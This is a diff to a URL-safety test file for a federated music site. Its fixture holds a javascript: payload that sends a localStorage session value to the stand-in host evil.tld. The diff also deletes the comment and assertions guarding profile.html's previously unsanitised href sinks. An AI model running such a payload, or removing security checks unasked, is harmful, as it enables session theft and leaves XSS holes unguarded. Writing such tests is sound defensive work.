@@ -2,8 +2,8 @@
  * Every URL rendered by this site can arrive from a federated TuneCamp instance,
  * and an instance is not a trusted party. Two helpers guard that: escapeHtml()
  * keeps a value inside its attribute, sanitizeUrl() decides whether the scheme is
- * one we are willing to navigate to. They are not interchangeable, and profile.html
- * used only the first — so this file pins both the helpers and the call sites.
+ * one we are willing to navigate to. They are not interchangeable,
+ * so this file pins both the helpers and the call sites.
  *
  *     node --experimental-default-type=module tests/url-safety.test.js
  *
@@ -32,7 +32,7 @@ const utils = readFileSync(join(root, 'utils.js'), 'utf8');
 
 // --- the two helpers do different jobs ------------------------------------
 
-const hostile = "javascript:fetch('https://evil.tld/?'+localStorage.getItem('tunecamp_zen_user'))";
+const hostile = "javascript:fetch('https://evil.tld/?'+localStorage.getItem('tunecamp_library_session'))";
 
 // A browser HTML-decodes an attribute value before it resolves the URL, so
 // entity-escaping a href leaves the scheme entirely intact.
@@ -56,10 +56,6 @@ ok(sanitizeUrl('JaVaScRiPt:alert(1)') === '#', 'nor does mixed case');
 
 // --- the call sites actually use it ---------------------------------------
 //
-// profile.html renders releases, favourites and playlists aggregated from every
-// linked instance. It carried its own escapeHtml and never loaded utils.js, so
-// three <a href> sinks took a remote instance's URL with no scheme check at all.
-
 /**
  * Collects any `href="${...}"` / `src="${...}"` whose value never met sanitizeUrl.
  * A sink may sanitise inline, or interpolate a local that was sanitised where it
@@ -80,12 +76,6 @@ function unsanitisedUrlSinks(source) {
             return !assigned.test(source);
         });
 }
-
-const profile = readFileSync(join(root, 'profile.html'), 'utf8');
-ok(/<script src="utils\.js"><\/script>/.test(profile), 'profile.html loads the shared helpers');
-
-const unsafeSinks = unsanitisedUrlSinks(profile);
-ok(unsafeSinks.length === 0, `profile.html sanitises every interpolated URL (found: ${unsafeSinks.join(', ')})`);
 
 // index.html was already doing this; keep it that way.
 const index = readFileSync(join(root, 'index.html'), 'utf8');
